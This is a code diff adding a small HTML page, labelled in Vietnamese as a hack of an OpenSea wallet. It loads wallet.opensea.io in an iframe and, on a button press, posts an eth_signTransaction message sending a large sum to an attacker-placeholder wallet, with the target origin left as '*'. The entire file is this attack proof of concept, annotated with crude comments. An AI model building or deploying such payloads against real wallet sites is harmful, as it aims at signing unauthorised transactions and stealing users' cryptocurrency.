@@ -1,0 +1,27 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Hacking OpenSea Wallet</title>
+</head>
+<body style="background-color: black; color: green;">
+    <h1>Trang Web Của Chủ Tịch</h1>
+    <button onclick="attack()">Bắn lệnh Hack vào Iframe</button>
+    <br><br>
+    
+    <iframe id="targetFrame" src="https://wallet.opensea.io" width="500" height="600"></iframe>
+
+    <script>
+        function attack() {
+            let iframe = document.getElementById("targetFrame").contentWindow;
+            // Thử bắn một cái lệnh láo vào xem cái ví có nhận không
+            let maliciousPayload = {
+                method: "eth_signTransaction",
+                params: [{ to: "VÍ_CỦA_MÀY", value: "9999999999" }]
+            };
+            // Gửi message đến iframe, "*" nghĩa là đéo thèm check origin
+            iframe.postMessage(maliciousPayload, "*");
+            alert("Đã bắn lệnh!");
+        }
+    </script>
+</body>
+</html>
